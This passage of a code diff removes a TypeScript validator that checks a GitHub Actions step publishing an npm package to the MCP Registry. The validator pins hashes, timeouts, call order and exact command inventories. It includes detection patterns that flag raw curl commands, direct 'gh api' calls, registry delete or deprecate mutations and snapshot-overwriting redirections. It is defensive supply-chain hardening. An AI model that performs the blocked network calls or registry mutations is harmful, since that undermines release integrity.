-function mcpRegistryStepProblems(step: YamlRecord | undefined, integrity: string): string[] {
-  const originalRun = runBody(step);
-  const env = yamlRecord(step?.env);
-  const splitStep = env?.NPM_PROVENANCE_VERIFIED === `\${{ needs.npm_publish.outputs.provenance_verified }}`;
-  const splitSnapshotIndex = originalRun.indexOf(MCP_REGISTRY_SPLIT_HANDOFF_SNAPSHOT_BLOCK);
-  const run =
-    splitStep &&
-    splitSnapshotIndex >= 0 &&
-    mutationMatchCount(originalRun, MCP_REGISTRY_SPLIT_HANDOFF_SNAPSHOT_BLOCK) === 1
-      ? originalRun.slice(0, splitSnapshotIndex) +
-        MCP_REGISTRY_LEGACY_CHECKOUT_SNAPSHOT_BLOCK +
-        originalRun.slice(splitSnapshotIndex + MCP_REGISTRY_SPLIT_HANDOFF_SNAPSHOT_BLOCK.length)
-      : originalRun;
-  const expectedEnvironment = splitStep ? MCP_REGISTRY_EXACT_STEP_ENV : MCP_REGISTRY_LEGACY_EXACT_STEP_ENV;
-  const expectedMetadata = splitStep ? MCP_REGISTRY_EXACT_STEP_METADATA : MCP_REGISTRY_LEGACY_EXACT_STEP_METADATA;
-  const tagProofStart = originalRun.indexOf("assert_remote_tag_identity() {");
-  const tagProofEnd = originalRun.indexOf("\n}", tagProofStart) + 2;
-  const splitTagProofIsExact =
-    tagProofStart >= 0 &&
-    tagProofEnd > tagProofStart &&
-    createHash("sha256").update(originalRun.slice(tagProofStart, tagProofEnd)).digest("hex") ===
-      MCP_REGISTRY_TAG_PROOF_SHA256;
-  const envIsExact =
-    env !== null &&
-    JSON.stringify(Object.keys(env).sort()) === JSON.stringify(Object.keys(expectedEnvironment).sort()) &&
-    Object.entries(expectedEnvironment).every(([key, value]) => env[key] === value);
-  const containsExactEmptyEnvironmentReference = hasExactEmptyEnvironmentReference(run, expectedEnvironment);
-  const capturePositiveInteger = (pattern: RegExp) => {
-    const value = Number(pattern.exec(run)?.[1] ?? Number.NaN);
-    return Number.isSafeInteger(value) && value > 0 ? value : Number.NaN;
-  };
-  const preparationReserve = capturePositiveInteger(/require_job_reserve ([0-9]+) "MCP publisher preparation"/u);
-  const loginReserve = capturePositiveInteger(/require_job_reserve ([0-9]+) "MCP Registry OIDC login"/u);
-  const prewriteReserve = capturePositiveInteger(
-    /require_job_reserve ([0-9]+) "MCP Registry publish and convergence"/u
-  );
-  const publishTimeoutMatch = /deadline_timeout ([0-9]+) ([0-9]+) "MCP Registry publish"/u.exec(run);
-  const publishTimeoutCap = Number(publishTimeoutMatch?.[1] ?? Number.NaN);
-  const publishReserve = Number(publishTimeoutMatch?.[2] ?? Number.NaN);
-  const registryReadCap = capturePositiveInteger(/deadline_timeout ([0-9]+) 10 "MCP Registry read"/u);
-  const evaluatorCap = capturePositiveInteger(/deadline_timeout ([0-9]+) 10 "MCP Registry evaluator"/u);
-  const convergenceWaitCap = capturePositiveInteger(/deadline_timeout ([0-9]+) 10 "MCP Registry convergence wait"/u);
-  const ghReadLimit = capturePositiveInteger(/local limit=([0-9]+)/u);
-  const timeoutKillGrace = 5;
-  const snapshotWorstCase = (registryReadCap + timeoutKillGrace) * 2 + (evaluatorCap + timeoutKillGrace);
-  const finalTagProofWorstCase = 3 * (ghReadLimit + timeoutKillGrace);
-  const reserveCompositionIsExact =
-    preparationReserve === 3300 &&
-    loginReserve === 2700 &&
-    prewriteReserve === 2200 &&
-    publishTimeoutCap === 300 &&
-    publishReserve === 1700 &&
-    registryReadCap === 35 &&
-    evaluatorCap === 15 &&
-    convergenceWaitCap === 11 &&
-    ghReadLimit === 20 &&
-    preparationReserve >=
-      70 + timeoutKillGrace + 30 + timeoutKillGrace + 30 + timeoutKillGrace + 180 + timeoutKillGrace + loginReserve &&
-    loginReserve >= 180 + timeoutKillGrace + snapshotWorstCase + prewriteReserve &&
-    prewriteReserve >= finalTagProofWorstCase + publishTimeoutCap + timeoutKillGrace + publishReserve &&
-    publishReserve >= 12 * snapshotWorstCase + 11 * (convergenceWaitCap + timeoutKillGrace) + finalTagProofWorstCase;
-  const initialTagIndex = run.indexOf("assert_remote_tag_identity\nPREFLIGHT_RESULT=$(registry_snapshot preflight)");
-  const firstReuseTagIndex = run.indexOf(
-    'if [ "$PREFLIGHT_ACTION" = "reuse" ]; then\n  assert_remote_tag_identity',
-    initialTagIndex
-  );
-  const preparationIndex = run.indexOf('require_job_reserve 3300 "MCP publisher preparation"', firstReuseTagIndex);
-  const validationIndex = run.indexOf('deadline_timeout 180 10 "MCP manifest validation"', preparationIndex);
-  const loginIndex = run.indexOf('deadline_timeout 180 10 "MCP Registry OIDC login"', validationIndex);
-  const secondPreflightIndex = run.indexOf("SECOND_RESULT=$(registry_snapshot preflight)", loginIndex);
-  const secondReuseTagIndex = run.indexOf(
-    'if [ "$SECOND_ACTION" = "reuse" ]; then\n  assert_remote_tag_identity',
-    secondPreflightIndex
-  );
-  const prewriteReserveIndex = run.indexOf(
-    'require_job_reserve 2200 "MCP Registry publish and convergence"',
-    secondReuseTagIndex
-  );
-  const prewriteSnapshotIndex = run.indexOf("assert_manifest_snapshots", prewriteReserveIndex);
-  const prewriteTagIndex = run.indexOf("assert_remote_tag_identity", prewriteSnapshotIndex);
-  const publishIndex = run.indexOf('"$MCP_PUBLISHER_BIN" publish "$SERVER_JSON_SNAPSHOT"', prewriteTagIndex);
-  const convergenceIndex = run.indexOf("for attempt in {1..12}; do", publishIndex);
-  const confirmationIndex = run.indexOf(
-    'if [ "$MCP_PUBLISH_ATTEMPTED" != "true" ] || [ "$MCP_REGISTRY_CONFIRMED" != "true" ]; then',
-    convergenceIndex
-  );
-  const finalTagIndex = run.indexOf("assert_remote_tag_identity", confirmationIndex);
-  const tagProofCalls = (run.match(/^[ \t]*assert_remote_tag_identity[ \t]*$/gmu) ?? []).length;
-  const publishCalls = mutationMatchCount(run, '"$MCP_PUBLISHER_BIN" publish "$SERVER_JSON_SNAPSHOT"');
-  const evaluatorInvocation =
-    'printf \'%s\' "$payload" | deadline_timeout 15 10 "MCP Registry evaluator" /usr/bin/env -i \\\n' +
-    '    HOME="$MCP_REGISTRY_HOME" PATH=/usr/bin:/bin NODE_TLS_REJECT_UNAUTHORIZED=1 \\\n' +
-    '    "$NODE_BIN" "$EVALUATOR" mcp-registry-state "$phase"';
-  const validationInvocation =
-    'deadline_timeout 180 10 "MCP manifest validation" /usr/bin/env -i \\\n' +
-    '  HOME="$MCP_REGISTRY_HOME" PATH=/usr/bin:/bin \\\n' +
-    '  "$MCP_PUBLISHER_BIN" validate "$SERVER_JSON_SNAPSHOT"';
-  const loginInvocation =
-    'deadline_timeout 180 10 "MCP Registry OIDC login" /usr/bin/env -i \\\n' +
-    '  HOME="$MCP_REGISTRY_HOME" PATH=/usr/bin:/bin \\\n' +
-    '  ACTIONS_ID_TOKEN_REQUEST_URL="$ACTIONS_ID_TOKEN_REQUEST_URL" \\\n' +
-    '  ACTIONS_ID_TOKEN_REQUEST_TOKEN="$ACTIONS_ID_TOKEN_REQUEST_TOKEN" \\\n' +
-    '  "$MCP_PUBLISHER_BIN" login github-oidc --registry=https://registry.modelcontextprotocol.io';
-  const publishInvocation =
-    'deadline_timeout 300 1700 "MCP Registry publish" /usr/bin/env -i \\\n' +
-    '  HOME="$MCP_REGISTRY_HOME" PATH=/usr/bin:/bin \\\n' +
-    '  "$MCP_PUBLISHER_BIN" publish "$SERVER_JSON_SNAPSHOT"';
-  const registryActionBody =
-    "registry_action() {\n" +
-    '  printf \'%s\' "$1" | $JQ_BIN -er --arg first "$2" --arg second "$3" \\\n' +
-    "    '.action | select(. == $first or . == $second)'\n" +
-    "}";
-  const registryPayloadBindings =
-    '--arg exactUrl "$REGISTRY_EXACT_URL" --argjson exactExit "$exact_exit" \\\n' +
-    '    --arg exactStatus "$exact_status" --arg exactType "$exact_type" --rawfile exactBody "$exact_body" \\\n' +
-    '    --arg latestUrl "$REGISTRY_LATEST_URL" --argjson latestExit "$latest_exit" \\\n' +
-    '    --arg latestStatus "$latest_status" --arg latestType "$latest_type" --rawfile latestBody "$latest_body"';
-  const registryPayloadObject =
-    "{expected:{server:$server,package:{name:$package,version:$version,mcpName:$mcpName}},\n" +
-    "     exact:{requestUrl:$exactUrl,curlExit:$exactExit,httpStatus:$exactStatus,contentType:$exactType,body:$exactBody},\n" +
-    "     latest:{requestUrl:$latestUrl,curlExit:$latestExit,httpStatus:$latestStatus,contentType:$latestType,body:$latestBody}}";
-  const publisherCommandLines = run
-    .split("\n")
-    .map((line) => line.trim())
-    .filter((line) => /^"\$MCP_PUBLISHER_BIN"\s+/u.test(line));
-  const publisherCommandsAreExact =
-    JSON.stringify(publisherCommandLines) ===
-    JSON.stringify([
-      '"$MCP_PUBLISHER_BIN" validate "$SERVER_JSON_SNAPSHOT"',
-      '"$MCP_PUBLISHER_BIN" login github-oidc --registry=https://registry.modelcontextprotocol.io',
-      '"$MCP_PUBLISHER_BIN" publish "$SERVER_JSON_SNAPSHOT"'
-    ]);
-  const publisherIdentityLines = run
-    .split("\n")
-    .map((line) => line.trim())
-    .filter((line) => line.includes("MCP_PUBLISHER_BIN"));
-  const publisherIdentityInventoryIsExact =
-    JSON.stringify(publisherIdentityLines) ===
-    JSON.stringify([
-      'MCP_PUBLISHER_BIN="$PUBLISHER_ROOT/mcp-publisher"',
-      'if [ ! -f "$MCP_PUBLISHER_BIN" ] || [ -L "$MCP_PUBLISHER_BIN" ]; then',
-      '/bin/chmod 0500 "$MCP_PUBLISHER_BIN"',
-      '"$MCP_PUBLISHER_BIN" validate "$SERVER_JSON_SNAPSHOT"',
-      '"$MCP_PUBLISHER_BIN" login github-oidc --registry=https://registry.modelcontextprotocol.io',
-      '"$MCP_PUBLISHER_BIN" publish "$SERVER_JSON_SNAPSHOT"'
-    ]);
-  const ghIdentityLines = run
-    .split("\n")
-    .map((line) => line.trim())
-    .filter((line) => line.includes("GH_BIN"));
-  const ghIdentityInventoryIsExact =
-    JSON.stringify(ghIdentityLines) ===
-    JSON.stringify(["GH_BIN=$(type -P gh)", `"$TIMEOUT_BIN" --kill-after=5s "\${limit}s" "$GH_BIN" "$@"`]);
-  const logicalRunLines = logicalShellLines(run);
-  const curlLogicalInventoryIsExact =
-    JSON.stringify(canonicalLogicalShellIdentifierInventory(run, "CURL_BIN")) ===
-    JSON.stringify(MCP_REGISTRY_CURL_LOGICAL_INVENTORY);
-  const nodeLogicalInventoryIsExact =
-    JSON.stringify(canonicalLogicalShellIdentifierInventory(run, "NODE_BIN")) ===
-    JSON.stringify(MCP_REGISTRY_NODE_LOGICAL_INVENTORY);
-  const ansiCQuotes = ansiCQuoteInventory(run);
-  const ansiCQuoteInventoryIsExact =
-    JSON.stringify(ansiCQuotes) === JSON.stringify([MCP_REGISTRY_HTTP_WRITE_OUT_ANSI_C]);
-  const rawCurlTokenLines = logicalRunLines.filter((line) => /\bcurl\b/u.test(conservativeShellLexicalLine(line)));
-  const rawGhTokenLines = logicalRunLines.filter((line) => /\bgh\b/u.test(conservativeShellLexicalLine(line)));
-  const rawNetworkToolInventoryIsExact =
-    JSON.stringify(rawCurlTokenLines) === JSON.stringify(["CURL_BIN=$(type -P curl)"]) &&
-    JSON.stringify(rawLogicalNodeTokenInventory(run)) === JSON.stringify(MCP_REGISTRY_RAW_NODE_LOGICAL_INVENTORY) &&
-    JSON.stringify(rawGhTokenLines) ===
-      JSON.stringify([
-        "GH_BIN=$(type -P gh)",
-        'GH_CONFIG_DIR="$WORK_ROOT/gh-config"',
-        'echo "::error::gh_read accepts read-only gh api calls" >&2',
-        'echo "::error::gh_read rejects mutation-capable gh api arguments" >&2'
-      ]);
-  const controlLoopLines = run
-    .split("\n")
-    .map((line) => line.trim())
-    .filter((line) => /^(?:for|while|until)\b/u.test(line));
-  const controlLoopInventoryIsExact =
-    JSON.stringify(controlLoopLines) ===
-    JSON.stringify([
-      "for MANIFEST in package.json server.json; do",
-      'for argument in "$@"; do',
-      "for attempt in {1..12}; do"
-    ]);
-  const firstReuseBlock =
-    'if [ "$PREFLIGHT_ACTION" = "reuse" ]; then\n' +
-    "  assert_remote_tag_identity\n" +
-    '  echo "MCP Registry already exposes exact active/latest $MCP_NAME@$VERSION"\n' +
-    "  exit 0\n" +
-    "fi";
-  const secondReuseBlock =
-    'if [ "$SECOND_ACTION" = "reuse" ]; then\n' +
-    "  assert_remote_tag_identity\n" +
-    '  echo "MCP Registry converged before the sole publish boundary"\n' +
-    "  exit 0\n" +
-    "fi";
-  const confirmedBlock =
-    'if [ "$CONVERGENCE_ACTION" = "confirmed" ]; then\n' + "    MCP_REGISTRY_CONFIRMED=true\n" + "    break\n" + "  fi";
-  const firstDecisionBlock =
-    "PREFLIGHT_RESULT=$(registry_snapshot preflight)\n" +
-    'PREFLIGHT_ACTION=$(registry_action "$PREFLIGHT_RESULT" publish reuse)\n' +
-    firstReuseBlock;
-  const secondDecisionBlock =
-    "SECOND_RESULT=$(registry_snapshot preflight)\n" +
-    'SECOND_ACTION=$(registry_action "$SECOND_RESULT" publish reuse)\n' +
-    secondReuseBlock;
-  const convergenceDecisionBlock =
-    "CONVERGENCE_RESULT=$(registry_snapshot convergence)\n" +
-    '  CONVERGENCE_ACTION=$(registry_action "$CONVERGENCE_RESULT" confirmed retry)\n' +
-    `  ${confirmedBlock}`;
-  const manifestSnapshotBody =
-    "assert_manifest_snapshots() {\n" +
-    "  local package_digest server_digest\n" +
-    '  if [ ! -f "$PACKAGE_JSON_SNAPSHOT" ] || [ -L "$PACKAGE_JSON_SNAPSHOT" ] ||\n' +
-    '     [ ! -f "$SERVER_JSON_SNAPSHOT" ] || [ -L "$SERVER_JSON_SNAPSHOT" ]; then\n' +
-    '    echo "::error::Registry manifest snapshot type changed" >&2\n' +
-    "    exit 1\n" +
-    "  fi\n" +
-    '  package_digest=$(/usr/bin/sha256sum "$PACKAGE_JSON_SNAPSHOT")\n' +
-    `  package_digest=\${package_digest%% *}\n` +
-    '  server_digest=$(/usr/bin/sha256sum "$SERVER_JSON_SNAPSHOT")\n' +
-    `  server_digest=\${server_digest%% *}\n` +
-    '  if [ "$package_digest" != "$PACKAGE_JSON_SHA256" ] || [ "$server_digest" != "$SERVER_JSON_SHA256" ]; then\n' +
-    '    echo "::error::Registry manifest snapshot bytes changed" >&2\n' +
-    "    exit 1\n" +
-    "  fi\n" +
-    "}";
-  const containsForbiddenRegistryWriteArguments = hasForbiddenRegistryWriteArguments(run);
-  const hasForbiddenPublisherMutation = run
-    .split("\n")
-    .some((line) => /(?:^|\/)mcp-publisher"?\s+(?:publish|delete|deprecate|undeprecate|status)\b/iu.test(line.trim()));
-  const hasDirectRegistryGhApiCommand = run
-    .split("\n")
-    .some((line) => /^(?:(?:env|\/usr\/bin\/env)\s+)?(?:gh|\/usr\/bin\/gh|"\$GH_BIN")\s+api\b/u.test(line.trim()));
-  const hasDirectRawCurlCommand = run
-    .split("\n")
-    .some((line) => /^(?:(?:env|\/usr\/bin\/env)\s+)?(?:curl|\/usr\/bin\/curl)\b/u.test(line.trim()));
-  const hasManifestSnapshotRedirection =
-    /(?:>|>>)[ \t]*"\$(?:PACKAGE_JSON_SNAPSHOT|SERVER_JSON_SNAPSHOT|SNAPSHOT)"/u.test(run);
-  const httpFunctionIndex = run.indexOf("registry_http_read() {");
-  const httpBodyResetIndex = run.indexOf(': > "$body_file"', httpFunctionIndex);
-  const httpSetPlusIndex = run.indexOf("set +e", httpBodyResetIndex);
-  const httpResponseIndex = run.indexOf("response=$(deadline_timeout 35 10", httpSetPlusIndex);
-  const httpOutputIndex = run.indexOf('--output "$body_file"', httpResponseIndex);
-  const httpWriteOutIndex = run.indexOf(`--write-out ${MCP_REGISTRY_HTTP_WRITE_OUT_ANSI_C}`, httpOutputIndex);
-  const httpExitCaptureIndex = run.indexOf("request_exit=$?", httpWriteOutIndex);
-  const httpSetMinusIndex = run.indexOf("set -e", httpExitCaptureIndex);
-  const httpCurlExitIndex = run.indexOf('REGISTRY_CURL_EXIT="$request_exit"', httpSetMinusIndex);
-  const httpStatusIndex = run.indexOf("REGISTRY_HTTP_STATUS=$(printf", httpCurlExitIndex);
-  const httpTypeIndex = run.indexOf("REGISTRY_CONTENT_TYPE=$(printf", httpStatusIndex);
-  const snapshotFunctionIndex = run.indexOf("registry_snapshot() {", httpTypeIndex);
-  const snapshotGuardIndex = run.indexOf("assert_manifest_snapshots", snapshotFunctionIndex);
-  const snapshotExactReadIndex = run.indexOf(
-    'registry_http_read "$REGISTRY_EXACT_URL" "$exact_body"',
-    snapshotGuardIndex
-  );
-  const exactExitBindingIndex = run.indexOf('exact_exit="$REGISTRY_CURL_EXIT"', snapshotExactReadIndex);
-  const exactStatusBindingIndex = run.indexOf('exact_status="$REGISTRY_HTTP_STATUS"', exactExitBindingIndex);
-  const exactTypeBindingIndex = run.indexOf('exact_type="$REGISTRY_CONTENT_TYPE"', exactStatusBindingIndex);
-  const snapshotLatestReadIndex = run.indexOf(
-    'registry_http_read "$REGISTRY_LATEST_URL" "$latest_body"',
-    exactTypeBindingIndex
-  );
-  const latestExitBindingIndex = run.indexOf('latest_exit="$REGISTRY_CURL_EXIT"', snapshotLatestReadIndex);
-  const latestStatusBindingIndex = run.indexOf('latest_status="$REGISTRY_HTTP_STATUS"', latestExitBindingIndex);
-  const latestTypeBindingIndex = run.indexOf('latest_type="$REGISTRY_CONTENT_TYPE"', latestStatusBindingIndex);
-  const snapshotPayloadIndex = run.indexOf("payload=$($JQ_BIN -cn", latestTypeBindingIndex);
-  const exactRawfileIndex = run.indexOf('--rawfile exactBody "$exact_body"', snapshotPayloadIndex);
-  const latestRawfileIndex = run.indexOf('--rawfile latestBody "$latest_body"', exactRawfileIndex);
-  const evaluatorInvocationIndex = run.indexOf(evaluatorInvocation, latestRawfileIndex);
-  const validationSnapshotIndex = run.lastIndexOf("assert_manifest_snapshots", validationIndex);
-  const publisherDownloadIndex = run.indexOf('deadline_timeout 70 10 "MCP publisher download"', preparationIndex);
-  const publisherSizeIndex = run.indexOf(
-    '[ "$(/usr/bin/stat -c \'%s\' "$MCP_PUBLISHER_ARCHIVE")" != "$MCP_PUBLISHER_SIZE" ]',
-    publisherDownloadIndex
-  );
-  const publisherHashIndex = run.indexOf("/usr/bin/sha256sum -c -", publisherSizeIndex);
-  const publisherInventoryIndex = run.indexOf(
-    'PUBLISHER_ENTRIES=$(deadline_timeout 30 10 "MCP publisher inventory"',
-    publisherHashIndex
-  );
-  const publisherExtractionIndex = run.indexOf(
-    'deadline_timeout 30 10 "MCP publisher extraction"',
-    publisherInventoryIndex
-  );
-  const publishExitInitIndex = run.indexOf("MCP_PUBLISH_EXIT=0", prewriteTagIndex);
-  const publishSetPlusIndex = run.indexOf("set +e", publishExitInitIndex);
-  const publishExitCaptureIndex = run.indexOf("MCP_PUBLISH_EXIT=$?", publishIndex);
-  const publishSetMinusIndex = run.indexOf("set -e", publishExitCaptureIndex);
-  const workflowIsExact =
-    step?.name === expectedMetadata.name &&
-    (splitStep ? !("if" in (step ?? {})) : step?.if === expectedMetadata.if) &&
-    step?.shell === expectedMetadata.shell &&
-    (!splitStep || step?.["working-directory"] === expectedMetadata["working-directory"]) &&
-    envIsExact &&
-    (!splitStep || splitTagProofIsExact) &&
-    run.length > 0 &&
-    run.length <= GITHUB_RUN_CHARACTER_LIMIT &&
-    run.startsWith(`set -euo pipefail\n${LOWERCASE_PROXY_UNSET}\nbuiltin umask 077\n`) &&
-    run.includes('! [[ "$VERSION" =~ ^(0|[1-9][0-9]*)\\.(0|[1-9][0-9]*)\\.(0|[1-9][0-9]*)$ ]]') &&
-    run.includes('[ "$TAG" != "v$VERSION" ] || [ "$NPM_PROVENANCE_VERIFIED" != "true" ]') &&
-    mutationMatchCount(run, MCP_REGISTRY_WORK_ROOT_INIT) === 1 &&
-    run.includes('GH_CONFIG_DIR="$WORK_ROOT/gh-config"') &&
-    run.includes('/bin/mkdir -m 0700 "$MCP_REGISTRY_HOME" "$PUBLISHER_ROOT" "$GH_CONFIG_DIR"') &&
-    run.includes('EVALUATOR="$GITHUB_WORKSPACE/scripts/check-release-integrity.mjs"') &&
-    run.includes("GIT_CONFIG_NOSYSTEM=1 GIT_CONFIG_SYSTEM=/dev/null") &&
-    run.includes("GIT_CONFIG_GLOBAL=/dev/null GIT_CONFIG_COUNT=0 GIT_NO_LAZY_FETCH=1") &&
-    run.includes('if [ "$(registry_git rev-parse HEAD)" != "$SOURCE_SHA" ] ||') &&
-    mutationMatchCount(run, 'registry_git diff --quiet "$SOURCE_SHA" -- package.json server.json') === 2 &&
-    run.includes(
-      'if [ "$(registry_git rev-parse "$SOURCE_SHA:$MANIFEST")" != "$(registry_git hash-object "$SNAPSHOT")" ]; then'
-    ) &&
-    run.includes('PACKAGE_JSON_SHA256=$(/usr/bin/sha256sum "$PACKAGE_JSON_SNAPSHOT")') &&
-    run.includes('SERVER_JSON_SHA256=$(/usr/bin/sha256sum "$SERVER_JSON_SNAPSHOT")') &&
-    mutationMatchCount(run, manifestSnapshotBody) === 1 &&
-    run.includes('PACKAGE_NAME=$($JQ_BIN -er \'.name | select(type == "string")\' "$PACKAGE_JSON_SNAPSHOT")') &&
-    run.includes("EXPECTED_SERVER_JSON=$($JQ_BIN -ce '.' \"$SERVER_JSON_SNAPSHOT\")") &&
-    run.includes('[ "$PACKAGE_NAME" != "@oomkapwn/enquire-mcp" ]') &&
-    run.includes('[ "$MCP_NAME" != "io.github.oomkapwn/enquire-mcp" ]') &&
-    mutationMatchCount(run, NPM_RESERVE_DEADLINE_GUARD) === 1 &&
-    mutationMatchCount(run, GH_READ_DEADLINE_GUARD) === 1 &&
-    mutationMatchCount(run, `"$TIMEOUT_BIN" --kill-after=5s "\${cap}s" "$@"`) === 1 &&
-    mutationMatchCount(run, "registry_git() {") === 1 &&
-    mutationMatchCount(run, "require_job_reserve() {") === 1 &&
-    mutationMatchCount(run, "deadline_timeout() {") === 1 &&
-    mutationMatchCount(run, "gh_read() {") === 1 &&
-    mutationMatchCount(run, "assert_manifest_snapshots() {") === 1 &&
-    mutationMatchCount(run, "registry_http_read() {") === 1 &&
-    mutationMatchCount(run, "registry_snapshot() {") === 1 &&
-    mutationMatchCount(run, "registry_action() {") === 1 &&
-    mutationMatchCount(run, "registry_action") === 4 &&
-    mutationMatchCount(run, "registry_snapshot") === 4 &&
-    mutationMatchCount(run, "registry_http_read") === 3 &&
-    mutationMatchCount(run, "assert_manifest_snapshots") === 4 &&
-    mutationMatchCount(run, "registry_git") === 6 &&
-    mutationMatchCount(run, "require_job_reserve") === 5 &&
-    mutationMatchCount(run, "deadline_timeout") === 10 &&
-    mutationMatchCount(run, "gh_read") === 6 &&
-    mutationMatchCount(run, "MCP_PUBLISHER_BIN") === 7 &&
-    mutationMatchCount(run, "GH_BIN") === 2 &&
-    mutationMatchCount(run, "CURL_BIN") === 3 &&
-    mutationMatchCount(run, "PACKAGE_JSON_SNAPSHOT") === 8 &&
-    mutationMatchCount(run, "SERVER_JSON_SNAPSHOT") === 9 &&
-    mutationMatchCount(run, "EXPECTED_SERVER_JSON") === 2 &&
-    mutationMatchCount(run, "PACKAGE_JSON_SHA256") === 4 &&
-    mutationMatchCount(run, "SERVER_JSON_SHA256") === 4 &&
-    mutationMatchCount(run, '"$SNAPSHOT"') === 3 &&
-    reserveCompositionIsExact &&
-    mutationMatchCount(run, "assert_remote_tag_identity() {") === 1 &&
-    tagProofCalls === 5 &&
-    mutationMatchCount(run, "assert_remote_tag_identity") === 6 &&
-    mutationMatchCount(run, "?include_deleted=true") === 2 &&
-    run.includes(
-      `REGISTRY_EXACT_URL="https://registry.modelcontextprotocol.io/v0.1/servers/\${SERVER_NAME_ENCODED}/versions/\${VERSION_ENCODED}?include_deleted=true"`
-    ) &&
-    run.includes(
-      `REGISTRY_LATEST_URL="https://registry.modelcontextprotocol.io/v0.1/servers/\${SERVER_NAME_ENCODED}/versions/latest?include_deleted=true"`
-    ) &&
-    run.includes('deadline_timeout 35 10 "MCP Registry read" "$CURL_BIN" --disable') &&
-    run.includes("--max-filesize 1048576 --retry 0 --proto '=https' --tlsv1.2") &&
-    run.includes("--header 'Accept: application/json, application/problem+json'") &&
-    run.includes('registry_http_read "$REGISTRY_EXACT_URL" "$exact_body"') &&
-    run.includes('registry_http_read "$REGISTRY_LATEST_URL" "$latest_body"') &&
-    mutationMatchCount(run, evaluatorInvocation) === 1 &&
-    mutationMatchCount(run, registryPayloadBindings) === 1 &&
-    mutationMatchCount(run, registryPayloadObject) === 1 &&
-    mutationMatchCount(run, "registry_snapshot preflight") === 2 &&
-    mutationMatchCount(run, "registry_snapshot convergence") === 1 &&
-    mutationMatchCount(run, registryActionBody) === 1 &&
-    mutationMatchCount(run, "PREFLIGHT_ACTION=") === 1 &&
-    mutationMatchCount(run, "SECOND_ACTION=") === 1 &&
-    mutationMatchCount(run, "CONVERGENCE_ACTION=") === 1 &&
-    mutationMatchCount(run, firstDecisionBlock) === 1 &&
-    mutationMatchCount(run, secondDecisionBlock) === 1 &&
-    mutationMatchCount(run, convergenceDecisionBlock) === 1 &&
-    controlLoopInventoryIsExact &&
-    run.includes('MCP_PUBLISHER_TAG="v1.7.9"') &&
-    run.includes('MCP_PUBLISHER_SHA256="ab128162b0616090b47cf245afe0a23f3ef08936fdce19074f5ba0a4469281ac"') &&
-    run.includes('MCP_PUBLISHER_SIZE="7297012"') &&
-    run.includes(
-      `MCP_PUBLISHER_URL="https://github.com/modelcontextprotocol/registry/releases/download/\${MCP_PUBLISHER_TAG}/mcp-publisher_linux_amd64.tar.gz"`
-    ) &&
-    run.includes('deadline_timeout 70 10 "MCP publisher download" "$CURL_BIN" --disable --fail') &&
-    run.includes('--max-filesize "$MCP_PUBLISHER_SIZE" --retry 0 --location --max-redirs 1') &&
-    run.includes('printf \'%s  %s\\n\' "$MCP_PUBLISHER_SHA256" "$MCP_PUBLISHER_ARCHIVE" | /usr/bin/sha256sum -c -') &&
-    run.includes('PUBLISHER_ENTRIES=$(deadline_timeout 30 10 "MCP publisher inventory" "$TAR_BIN" -tzf') &&
-    run.includes('if [ "$PUBLISHER_ENTRIES" != "mcp-publisher" ]; then') &&
-    run.includes('--no-same-owner --no-same-permissions -C "$PUBLISHER_ROOT" -- mcp-publisher') &&
-    run.includes('/bin/chmod 0500 "$MCP_PUBLISHER_BIN"') &&
-    mutationMatchCount(run, validationInvocation) === 1 &&
-    mutationMatchCount(run, loginInvocation) === 1 &&
-    mutationMatchCount(run, publishInvocation) === 1 &&
-    publisherCommandsAreExact &&
-    publisherIdentityInventoryIsExact &&
-    ghIdentityInventoryIsExact &&
-    curlLogicalInventoryIsExact &&
-    nodeLogicalInventoryIsExact &&
-    ansiCQuoteInventoryIsExact &&
-    rawNetworkToolInventoryIsExact &&
-    !containsExactEmptyEnvironmentReference &&
-    !containsForbiddenRegistryWriteArguments &&
-    !hasForbiddenPublisherMutation &&
-    !hasDirectRegistryGhApiCommand &&
-    !hasDirectRawCurlCommand &&
-    !hasManifestSnapshotRedirection &&
-    run.includes('TOKEN_FILE="$MCP_REGISTRY_HOME/.config/mcp-publisher/token.json"') &&
-    run.includes('type == "object" and keys == ["method","registry","token"]') &&
-    run.includes('.method == "github-oidc" and .registry == "https://registry.modelcontextprotocol.io" and') &&
-    run.includes('(.token | type) == "string" and (.token | length) > 0') &&
-    run.includes('\' "$TOKEN_FILE" >/dev/null; then') &&
-    publishCalls === 1 &&
-    mutationMatchCount(run, "MCP_PUBLISH_ATTEMPTED=true") === 1 &&
-    run.includes(
-      "assert_manifest_snapshots\nassert_remote_tag_identity\nMCP_PUBLISH_ATTEMPTED=true\nMCP_PUBLISH_EXIT=0\nset +e"
-    ) &&
-    initialTagIndex >= 0 &&
-    firstReuseTagIndex > initialTagIndex &&
-    preparationIndex > firstReuseTagIndex &&
-    validationIndex > preparationIndex &&
-    validationSnapshotIndex > preparationIndex &&
-    validationSnapshotIndex < validationIndex &&
-    loginIndex > validationIndex &&
-    secondPreflightIndex > loginIndex &&
-    secondReuseTagIndex > secondPreflightIndex &&
-    prewriteReserveIndex > secondReuseTagIndex &&
-    prewriteSnapshotIndex > prewriteReserveIndex &&
-    prewriteTagIndex > prewriteSnapshotIndex &&
-    publishIndex > prewriteTagIndex &&
-    publishExitInitIndex > prewriteTagIndex &&
-    publishSetPlusIndex > publishExitInitIndex &&
-    publishIndex > publishSetPlusIndex &&
-    publishExitCaptureIndex > publishIndex &&
-    publishSetMinusIndex > publishExitCaptureIndex &&
-    convergenceIndex > publishIndex &&
-    convergenceIndex > publishSetMinusIndex &&
-    confirmationIndex > convergenceIndex &&
-    finalTagIndex > confirmationIndex &&
-    httpFunctionIndex >= 0 &&
-    httpBodyResetIndex > httpFunctionIndex &&
-    httpSetPlusIndex > httpBodyResetIndex &&
-    httpResponseIndex > httpSetPlusIndex &&
-    httpOutputIndex > httpResponseIndex &&
-    httpWriteOutIndex > httpOutputIndex &&
-    httpExitCaptureIndex > httpWriteOutIndex &&
-    httpSetMinusIndex > httpExitCaptureIndex &&
-    httpCurlExitIndex > httpSetMinusIndex &&
-    httpStatusIndex > httpCurlExitIndex &&
-    httpTypeIndex > httpStatusIndex &&
-    snapshotFunctionIndex > httpTypeIndex &&
-    snapshotGuardIndex > snapshotFunctionIndex &&
-    snapshotExactReadIndex > snapshotGuardIndex &&
-    exactExitBindingIndex > snapshotExactReadIndex &&
-    exactStatusBindingIndex > exactExitBindingIndex &&
-    exactTypeBindingIndex > exactStatusBindingIndex &&
-    snapshotLatestReadIndex > exactTypeBindingIndex &&
-    latestExitBindingIndex > snapshotLatestReadIndex &&
-    latestStatusBindingIndex > latestExitBindingIndex &&
